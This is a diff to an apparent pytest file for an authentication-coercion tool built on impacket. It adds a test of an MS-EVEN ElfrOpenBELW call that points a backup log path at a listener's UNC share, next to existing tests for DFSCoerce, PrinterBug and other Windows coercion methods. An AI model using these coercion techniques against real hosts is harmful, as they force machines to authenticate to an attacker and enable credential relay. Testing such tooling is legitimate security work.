@@ -7,7 +7,7 @@ authenticates while processing the path, whatever it then returns.
 """
 
 import pytest
-from impacket.dcerpc.v5 import rprn
+from impacket.dcerpc.v5 import even, rprn
 from impacket.dcerpc.v5.rpcrt import DCERPCException
 from impacket.uuid import uuidtup_to_bin
 
@@ -130,6 +130,19 @@ def test_dfscoerce_names_the_listener_as_the_server(rpc):
     assert request.opnum == 13
 
 
+def test_mseven_opens_a_backup_log_on_the_listener(rpc):
+    attempt = coercion.mseven(PAYLOAD, LISTENER)
+
+    assert attempt == CoercionAttempt("mseven", True, "call returned success")
+    assert rpc["pipes"] == [r"\eventlog"]
+    assert bindings(rpc) == [uuidtup_to_bin(("82273fdc-e32a-18c3-3f78-827929dc23ea", "0.0"))]
+    request = requests(rpc)[0]
+    assert isinstance(request, even.ElfrOpenBELW) and request.opnum == 9
+    assert request["BackupFileName"] == f"\\??\\UNC\\{LISTENER}\\share\\file"
+    # The request must serialize: a wrong field type only shows when it is packed.
+    assert LISTENER.encode("utf-16-le") in request.getData()
+
+
 def test_printerbug_asks_for_notifications_at_the_listener(rpc):
     attempt = coercion.printerbug(PAYLOAD, LISTENER)
 
@@ -172,7 +185,8 @@ def test_a_failed_bind_is_not_dispatched(rpc):
 
 def test_every_method_runs_when_none_is_answered(rpc):
     rpc["errors"] = dict.fromkeys(
-        (r"\efsrpc", r"\lsarpc", r"\netdfs", r"\spoolss"), DCERPCException(error_code=5)
+        (r"\efsrpc", r"\lsarpc", r"\netdfs", r"\spoolss", r"\eventlog"),
+        DCERPCException(error_code=5),
     )
 
     attempts = coerce(PAYLOAD, LISTENER)
